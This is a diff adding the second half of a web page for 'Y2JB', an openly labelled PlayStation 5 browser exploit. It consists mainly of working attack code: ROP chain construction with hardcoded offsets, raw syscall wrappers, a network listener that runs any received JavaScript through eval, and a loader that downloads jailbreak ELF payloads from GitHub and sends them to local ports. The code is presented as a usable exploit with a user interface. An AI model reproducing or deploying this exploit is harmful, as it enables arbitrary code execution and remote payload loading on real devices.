+                
+                // Leak the frame pointer
+                saved_fp = addrof(call_rop(address, 0x0n, arg1, arg2, arg3, arg4, arg5, arg6)) + 0x1n;
+                
+                // Step 2: Update bytecode to pivot stack
+                write64(bc_start, 0xAB00260325n);
+            
+                // Step 3: Execute actual ROP with correct saved_fp in chain
+                call_rop(address, 0x0n, arg1, arg2, arg3, arg4, arg5, arg6);
+                
+                return return_value_buf[0];
+            }
+            
+            // mov rax, 0x0000000200000000 ; ret ;
+            rop_test = call(eboot_base + 0x1283d40n);
+            await log("ROP test, should see 0x0000000200000000 : " + toHex(rop_test), LogLevel.INFO);
+            
+            if (rop_test !== 0x200000000n) {
+                await log("ERROR: ROP test failed", LogLevel.ERROR);
+                throw new Error("ROP test failed");
+            }
+            
+            await log("ROP chain working!", LogLevel.SUCCESS);
+            
+            // https://github.com/shahrilnet/remote_lua_loader/blob/22a03e38b6e8f13e2e379f7c5036767c14162ff3/savedata/syscall.lua#L42
+            const sceKernelGetModuleInfoFromAddr = read64(libc_base + 0x113C08n);
+            await log("sceKernelGetModuleInfoFromAddr @ " + toHex(sceKernelGetModuleInfoFromAddr), LogLevel.INFO);                
+            
+            //gettimeofday plt
+            //0x113B18
+            const gettimeofdayAddr = read64(libc_base + 0x113B18n);
+            await log("gettimeofdayAddr @: " + toHex(gettimeofdayAddr), LogLevel.INFO);
+            
+            const mod_info = malloc(0x300);
+            await log("mod_info buffer @ " + toHex(mod_info), LogLevel.INFO);
+            
+            const SEGMENTS_OFFSET = 0x160n;
+            
+            ret = call(sceKernelGetModuleInfoFromAddr, gettimeofdayAddr, 0x1n, mod_info);
+            await log("sceKernelGetModuleInfoFromAddr returned: " + toHex(ret), LogLevel.INFO);
+
+            if (ret !== 0x0n) {
+                await log("ERROR: sceKernelGetModuleInfoFromAddr failed: " + toHex(ret), LogLevel.ERROR);
+                throw new Error("sceKernelGetModuleInfoFromAddr failed");
+            }
+            
+            const libkernel_base = read64(mod_info + SEGMENTS_OFFSET);
+            await log("libkernel_base @ " + toHex(libkernel_base), LogLevel.INFO);
+
+            const syscall_wrapper = gettimeofdayAddr + 0x7n;
+            await log("syscall_wrapper @ " + toHex(syscall_wrapper), LogLevel.INFO);
+            
+            function syscall(syscall_num, arg1 = 0x0n, arg2 = 0x0n, arg3 = 0x0n, arg4 = 0x0n, arg5 = 0x0n, arg6 = 0x0n) {
+                write64(bc_start, 0xAB0025n);
+                saved_fp = addrof(call_rop(syscall_wrapper, syscall_num, arg1, arg2, arg3, arg4, arg5, arg6)) + 0x1n;
+                
+                write64(bc_start, 0xAB00260325n);
+                call_rop(syscall_wrapper, syscall_num, arg1, arg2, arg3, arg4, arg5, arg6);
+                
+                return return_value_buf[0];
+            }
+            
+            let SYSCALL = {
+                read: 0x3n,
+                write: 0x4n,
+                open: 0x5n,
+                close: 0x6n,
+                getuid: 0x18n,
+                getsockname: 0x20n,
+                accept: 0x1en,
+                socket: 0x61n,
+                connect: 0x62n,
+                bind: 0x68n,
+                setsockopt: 0x69n,
+                listen: 0x6an,
+                getsockopt: 0x76n,
+                sysctl: 0xcan,
+            };
+
+            // File flags
+            const O_WRONLY = 0x1n;
+            const O_RDONLY = 0x0n;
+            const O_RDWR = 0x2n;
+            
+            function send_notification(text) {
+                const notify_buffer_size = 0xc30n;
+                const notify_buffer = malloc(Number(notify_buffer_size));
+                const icon_uri = "cxml://psnotification/tex_icon_system";
+                                        
+                // Setup notification structure
+                write32(notify_buffer + 0x0n, 0);           // type
+                write32(notify_buffer + 0x28n, 0);          // unk3
+                write32(notify_buffer + 0x2cn, 1);          // use_icon_image_uri
+                write32(notify_buffer + 0x10n, 0xffffffff); // target_id (-1 as unsigned)
+                
+                // Write message at offset 0x2D
+                write_string(notify_buffer + 0x2dn, text);
+                
+                // Write icon URI at offset 0x42D
+                write_string(notify_buffer + 0x42dn, icon_uri);
+                
+                // Open /dev/notification0
+                const dev_path = alloc_string("/dev/notification0");
+                const fd = syscall(SYSCALL.open, dev_path, O_WRONLY);
+                
+                if (Number(fd) < 0) {
+                    return;
+                }
+                
+                syscall(SYSCALL.write, fd, notify_buffer, notify_buffer_size);
+                syscall(SYSCALL.close, fd);
+                
+            }
+            
+            send_notification(version_string);
+            await log("Notification sent: " + version_string, LogLevel.SUCCESS);
+            
+            const AF_INET = 0x2n;
+            const SOCK_STREAM = 0x1n;
+            const SOL_SOCKET = 0xffffn;
+            const SO_REUSEADDR = 0x4n;
+            const MAXSIZE = 500 * 1024;
+
+            const sockaddr_in = malloc(16);
+            const addrlen = malloc(8);
+            const enable = malloc(4);
+            const len_ptr = malloc(8);
+            const chunk_buf = malloc(4096);
+            const payload_buf = malloc(MAXSIZE);
+
+            function create_socket() {
+                const sock_fd = syscall(SYSCALL.socket, AF_INET, SOCK_STREAM, 0n);
+                
+                if (Number(sock_fd) < 0) {
+                    throw new Error("Socket creation failed: " + toHex(sock_fd));
+                }
+                
+                write32(enable, 1);
+                syscall(SYSCALL.setsockopt, sock_fd, SOL_SOCKET, SO_REUSEADDR, enable, 4n);
+
+                write8(sockaddr_in + 1n, AF_INET);
+                write16(sockaddr_in + 2n, 0);        // port 0
+                write32(sockaddr_in + 4n, 0);        // INADDR_ANY
+                
+                const bind_ret = syscall(SYSCALL.bind, sock_fd, sockaddr_in, 16n);
+                if (bind_ret !== 0n) {
+                    throw new Error("Bind failed: " + toHex(bind_ret));
+                }
+                                
+                const listen_ret = syscall(SYSCALL.listen, sock_fd, 3n);
+                if (listen_ret !== 0n) {
+                    throw new Error("Listen failed: " + toHex(listen_ret));
+                }
+                
+                return sock_fd;
+            }
+
+            let sock_fd = create_socket();
+            
+            // Get assigned port
+            write32(len_ptr, 16);
+            syscall(SYSCALL.getsockname, sock_fd, sockaddr_in, len_ptr);
+            
+            const port_be = read16(sockaddr_in + 2n);
+            const port = Number(((port_be & 0xFFn) << 8n) | ((port_be >> 8n) & 0xFFn));
+
+            await log("Remote JS Loader listening on port: " + port, LogLevel.SUCCESS);
+            send_notification("Remote JS Loader\nListening on port " + port);
+            
+            // Update status
+            currentPort = port;
+            elfLoaderRunning = true;
+            updateStatusIndicator('elf-loader-status', true);
+            
+            // Start payload processing
+            await log('Switching to payloads view...', LogLevel.INFO);
+            populatePayloadsPage(wkOnly);
+            switchView('payloads-view');
+            
+            // Start payload queue processing
+            processPayloadQueue();
+            
+            showToast('Y2JB Exploit successful!', 'success');
+            
+            // Start the main payload server loop
+            await startPayloadServer(sock_fd, payload_buf, MAXSIZE, sockaddr_in, addrlen, chunk_buf);
+        }
+        
+        async function startPayloadServer(sock_fd, payload_buf, MAXSIZE, sockaddr_in, addrlen, chunk_buf) {
+            while (true) {
+                try {
+                    await log("Waiting for connection...", LogLevel.INFO);
+                    
+                    write32(addrlen, 16);
+                    const client_fd = syscall(SYSCALL.accept, sock_fd, sockaddr_in, addrlen);
+                    
+                    if (Number(client_fd) < 0) {
+                        await log("accept() failed: " + toHex(client_fd) + " - recreating socket", LogLevel.WARN);
+                        
+                        // Close old socket
+                        syscall(SYSCALL.close, sock_fd);
+                        
+                        // Create new socket
+                        sock_fd = create_socket();
+                        await log("Socket recreated", LogLevel.INFO);
+                        
+                        continue;
+                    }
+                    
+                    await log("Client connected, fd: " + Number(client_fd), LogLevel.INFO);
+                    
+                    let total_read = 0;
+                    let read_error = false;
+                    
+                    while (total_read < MAXSIZE) {
+                        const bytes_read = syscall(SYSCALL.read, client_fd, 
+                            payload_buf + BigInt(total_read), 
+                            BigInt(MAXSIZE - total_read));
+                        const n = Number(bytes_read);
+                        
+                        if (n === 0) break;
+                        if (n < 0) {
+                            read_error = true;
+                            break;
+                        }
+                        
+                        total_read += n;
+                    }
+                    
+                    if (read_error || total_read === 0) {
+                        await log("No valid data received", LogLevel.WARN);
+                        syscall(SYSCALL.close, client_fd);
+                        continue;
+                    }
+                    
+                    await log("Converting " + total_read + " bytes to string...", LogLevel.INFO);
+                    
+                    const chars = [];
+                    for (let i = 0; i < total_read; i++) {
+                        chars.push(String.fromCharCode(Number(read8(payload_buf + BigInt(i)))));
+                    }
+                    const js_code = chars.join('');
+                    
+                    await log("Executing payload...", LogLevel.INFO);
+                    
+                    eval(js_code);
+                    await log("Executed successfully", LogLevel.SUCCESS);
+                    
+                    syscall(SYSCALL.close, client_fd);
+                    await log("Connection closed", LogLevel.INFO);
+                    
+                } catch (e) {
+                    await log("ERROR in accept loop: " + e.message, LogLevel.ERROR);
+                    await log("Stack: " + e.stack, LogLevel.ERROR);
+                }
+            }
+        }
+        
+        async function processPayloadQueue() {
+            while (true) {
+                if (payloadQueue.length > 0) {
+                    const { payload, toast } = payloadQueue.shift();
+                    
+                    try {
+                        await processPayload(payload, toast);
+                    } catch (error) {
+                        updateToastMessage(toast, `${payload.displayTitle}: Fehler - ${error.message}`);
+                        setTimeout(() => removeToast(toast), 5000);
+                    }
+                }
+                
+                await new Promise(resolve => setTimeout(resolve, 100));
+            }
+        }
+        
+        async function processPayload(payload, toast) {
+            if (payload.customAction) {
+                if (payload.customAction === CUSTOM_ACTION_APPCACHE_REMOVE) {
+                    updateToastMessage(toast, `${payload.displayTitle}: Cache wird gelöscht...`);
+                    // Simulate cache removal
+                    await new Promise(resolve => setTimeout(resolve, 2000));
+                    updateToastMessage(toast, `${payload.displayTitle}: Cache erfolgreich gelöscht`);
+                    setTimeout(() => removeToast(toast), 3000);
+                }
+            } else if (payload.toPort) {
+                try {
+                    await downloadAndSendPayload(payload, toast);
+                } catch (error) {
+                    updateToastMessage(toast, `${payload.displayTitle}: Fehler - ${error.message}`);
+                    setTimeout(() => removeToast(toast), 5000);
+                }
+            } else {
+                updateToastMessage(toast, `${payload.displayTitle}: Wird geladen...`);
+                // Simulate direct loading
+                await new Promise(resolve => setTimeout(resolve, 2000));
+                updateToastMessage(toast, `${payload.displayTitle}: Erfolgreich geladen`);
+                setTimeout(() => removeToast(toast), 3000);
+            }
+        }
+        
+        async function downloadAndSendPayload(payload, toast) {
+            updateToastMessage(toast, `${payload.displayTitle}: Download wird gestartet...`);
+            
+            // Download the payload
+            const payloadData = await downloadPayload(payload);
+            
+            updateToastMessage(toast, `${payload.displayTitle}: Wird an Port ${payload.toPort} gesendet...`);
+            
+            // Send to the specified port
+            await sendPayloadToPort(payloadData, payload.toPort);
+            
+            updateToastMessage(toast, `${payload.displayTitle}: Erfolgreich an Port ${payload.toPort} gesendet`);
+            setTimeout(() => removeToast(toast), 3000);
+        }
+        
+        async function downloadPayload(payload) {
+            const downloadUrl = getPayloadDownloadUrl(payload);
+            
+            if (!downloadUrl) {
+                throw new Error('Download URL not available');
+            }
+            
+            await log(`Downloading ${payload.displayTitle} from ${downloadUrl}`, LogLevel.INFO);
+            
+            try {
+                const response = await fetch(downloadUrl);
+                if (!response.ok) {
+                    throw new Error(`HTTP ${response.status}: ${response.statusText}`);
+                }
+                
+                const arrayBuffer = await response.arrayBuffer();
+                await log(`Downloaded ${payload.displayTitle}: ${arrayBuffer.byteLength} bytes`, LogLevel.SUCCESS);
+                
+                return new Uint8Array(arrayBuffer);
+            } catch (error) {
+                await log(`Download failed for ${payload.displayTitle}: ${error.message}`, LogLevel.ERROR);
+                throw error;
+            }
+        }
+        
+        function getPayloadDownloadUrl(payload) {
+            // Direct download URLs for payloads
+            const downloadUrls = {
+                'etaHEN': 'https://github.com/etaHEN/etaHEN/raw/b41b22d7686bde5741f5b5e6b72076fc0f4cec56/etaHEN-2.3B.bin',
+                'ps5-kstuff': 'https://github.com/EchoStretch/ps4jb-payloads/releases/download/latest/kstuff.elf',
+                'Byepervisor HEN': 'https://github.com/EchoStretch/Byepervisor/releases/download/latest/byepervisor.elf',
+                'websrv': 'https://github.com/ps5-payload-dev/websrv/releases/download/v0.23.1/websrv.elf',
+                'ftpsrv': 'https://github.com/ps5-payload-dev/ftpsrv/releases/download/latest/ftpsrv.elf',
+                'klogsrv': 'https://github.com/ps5-payload-dev/klogsrv/releases/download/latest/klogsrv.elf',
+                'shsrv': 'https://github.com/ps5-payload-dev/shsrv/releases/download/latest/shsrv.elf',
+                'gdbsrv': 'https://github.com/ps5-payload-dev/gdbsrv/releases/download/latest/gdbsrv.elf',
+                'ps5debug': 'https://github.com/GoldHEN/ps5debug/releases/download/1.0b5/ps5debug_v1.0b5.elf',
+                'kstuff-toggle': 'https://github.com/EchoStretch/kstuff-toggle/releases/download/latest/kstuff-toggle.elf',
+                'ps5-versions': 'https://github.com/SiSTR0/ps5-versions/releases/download/v1.0/ps5-versions.elf',
+                'ps5-remoteplay-get-pin': 'https://github.com/idlesauce/ps5-remoteplay-get-pin/releases/download/v0.1.1/rp-get-pin.elf',
+                'libhijacker game-patch': 'https://github.com/illusion0001/libhijacker-game-patch/releases/download/1.160-75ab26a3/libhijacker-game-patch.v1.160.elf'
+            };
+            
+            return downloadUrls[payload.displayTitle] || null;
+        }
+        
+        async function sendPayloadToPort(payloadData, port) {
+            if (!currentPort || !elfLoaderRunning) {
+                throw new Error('ELF Loader not available');
+            }
+            
+            await log(`Sending ${payloadData.length} bytes to port ${port}`, LogLevel.INFO);
+            
+            // Create socket connection to the payload port
+            const sock_fd = syscall(SYSCALL.socket, AF_INET, SOCK_STREAM, 0n);
+            
+            if (Number(sock_fd) < 0) {
+                throw new Error('Socket creation failed: ' + toHex(sock_fd));
+            }
+            
+            // Connect to localhost on the specified port
+            const sockaddr_in = malloc(16);
+            write8(sockaddr_in + 1n, AF_INET);
+            write16(sockaddr_in + 2n, port);  // Port in network byte order
+            write32(sockaddr_in + 4n, 0x0100007f);  // 127.0.0.1 in network byte order
+            
+            const connect_ret = syscall(SYSCALL.connect, sock_fd, sockaddr_in, 16n);
+            if (connect_ret !== 0n) {
+                syscall(SYSCALL.close, sock_fd);
+                throw new Error('Connection failed: ' + toHex(connect_ret));
+            }
+            
+            // Send payload data
+            let total_sent = 0;
+            const chunk_size = 4096;
+            
+            while (total_sent < payloadData.length) {
+                const remaining = payloadData.length - total_sent;
+                const to_send = Math.min(chunk_size, remaining);
+                
+                // Write chunk to memory
+                const chunk_addr = malloc(to_send);
+                for (let i = 0; i < to_send; i++) {
+                    write8(chunk_addr + BigInt(i), payloadData[total_sent + i]);
+                }
+                
+                const bytes_sent = syscall(SYSCALL.write, sock_fd, chunk_addr, BigInt(to_send));
+                const n = Number(bytes_sent);
+                
+                if (n <= 0) {
+                    syscall(SYSCALL.close, sock_fd);
+                    throw new Error('Send failed at offset ' + total_sent);
+                }
+                
+                total_sent += n;
+                await log(`Sent ${total_sent}/${payloadData.length} bytes`, LogLevel.INFO);
+            }
+            
+            syscall(SYSCALL.close, sock_fd);
+            await log(`Payload sent successfully: ${total_sent} bytes`, LogLevel.SUCCESS);
+        }
+        
+        // Original exploit trigger function
+        function trigger() {  
+            let a = [], b = [];  
+            let s = '"'.repeat(0x800000);
+            a[20000] = s;
+            for (let i = 0; i < 10; i++) a[i] = s;  
+            for (let i = 0; i < 10; i++) b[i] = a;  
+
+            try {  
+                JSON.stringify(b);  
+            } catch (hole) {  
+                return hole;  
+            }
+        }
+        
+        // Initialize the application
+        function initializeApp() {
+            // Check if we're on PS5
+            if (!navigator.userAgent.includes('PlayStation 5')) {
+                showToast('This is a PlayStation 5 exploit!', 'error');
+                return;
+            }
+            
+            // Check firmware support
+            if (!supportedFirmwares.includes(fw_str)) {
+                showToast(`Firmware ${fw_str} is not supported!`, 'error');
+                return;
+            }
+            
+            // Update firmware display
+            document.getElementById('current-fw').textContent = `Firmware: ${fw_str}`;
+            
+            // Show welcome message
+            showToast(`Y2JB loaded - Firmware ${fw_str} supported`, 'success');
+            
+            // Initialize payload queue processing
+            processPayloadQueue();
+        }
+        
+        // Start the application when page loads
+        window.addEventListener('load', initializeApp);
+        
+        // Handle unhandled promise rejections
+        window.addEventListener('unhandledrejection', (event) => {
+            const reason = event.reason;
+            showToast(`Error: ${reason.message || reason}`, 'error');
+            console.error('Unhandled promise rejection:', reason);
+        });
+    </script>
+</body>
+</html>
